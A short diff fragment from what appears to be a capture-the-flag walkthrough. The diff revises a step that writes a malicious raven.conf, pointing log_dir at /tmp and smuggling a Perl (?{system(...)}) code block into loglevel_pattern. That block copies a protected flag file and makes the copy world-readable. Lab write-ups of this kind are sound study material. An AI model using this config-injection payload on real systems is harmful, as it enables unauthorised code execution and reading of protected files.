@@ -40,7 +40,8 @@ empty file → the per-line loop never runs the match):
 mkdir -p /tmp/ravenlogs
 echo "INFO: hello" > /tmp/ravenlogs/app.log
 
-# 2. malicious config: hijack log_dir, and smuggle Perl into loglevel_pattern
+# 2. malicious config (also saved as raven.conf in this folder):
+#    hijack log_dir, and smuggle Perl into loglevel_pattern
 cat > /etc/raven/raven.conf << 'EOF'
 log_dir=/tmp/ravenlogs
 loglevel_pattern=(?{system("cat /home/flag06/.flag > /tmp/flag06.txt; chmod 666 /tmp/flag06.txt")})
